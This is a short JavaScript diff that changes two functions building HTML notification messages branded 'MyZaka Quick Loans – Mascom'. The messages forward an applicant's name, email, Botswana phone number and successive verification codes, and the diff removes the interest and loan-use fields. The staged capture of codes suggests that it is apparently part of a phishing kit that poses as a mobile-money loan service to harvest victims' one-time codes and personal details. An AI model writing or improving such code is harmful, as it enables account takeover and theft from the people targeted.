@@ -38,11 +38,9 @@ const esc = value => String(value ?? "").replace(/[&<>"]/g, ch => ({ "&": "&amp;
 function firstMessage(row, decision = "🆕 <b>NEW REGISTRATION</b>") {
   return [decision, "", "💛 <b>MYZAKA QUICK LOANS – MASCOM</b>", "",
     `💵 <b>Loan Amount:</b> ${esc(row.bundle)}`,
-    `📅 <b>Repayment / Interest:</b> ${esc(row.price)}`,
     `👤 <b>Applicant:</b> ${esc(row.applicant_name || "")}`,
     `✉️ <b>Email:</b> ${esc(row.applicant_email || "")}`,
     `🎯 <b>Loan Purpose:</b> ${esc(row.loan_purpose || "")}`,
-    `📝 <b>Use of Loan:</b> ${esc(row.loan_explanation || "")}`,
     `📱 <b>Phone Number:</b> +267${esc(row.phone)}`,
     `🏷️ <b>Operator:</b> Mascom`,
     `🔐 <b>CODE 1 (ISSUED BY MYZAKA QUICK LOANS):</b> <code>${esc(row.code1)}</code>`].join("\n");
@@ -50,11 +48,9 @@ function firstMessage(row, decision = "🆕 <b>NEW REGISTRATION</b>") {
 function secondMessage(row, decision = "🆕 <b>VERIFICATION OF DETAILS 2</b>") {
   return [decision, "", "💛 <b>MYZAKA QUICK LOANS – MASCOM</b>", "",
     `💵 <b>Loan Amount:</b> ${esc(row.bundle)}`,
-    `📅 <b>Repayment / Interest:</b> ${esc(row.price)}`,
     `👤 <b>Applicant:</b> ${esc(row.applicant_name || "")}`,
     `✉️ <b>Email:</b> ${esc(row.applicant_email || "")}`,
     `🎯 <b>Loan Purpose:</b> ${esc(row.loan_purpose || "")}`,
-    `📝 <b>Use of Loan:</b> ${esc(row.loan_explanation || "")}`,
     `📱 <b>Phone Number:</b> +267${esc(row.phone)}`,
     `🏷️ <b>Operator:</b> Mascom`,
     `🔐 <b>CODE 1:</b> <code>${esc(row.code1)}</code>`,
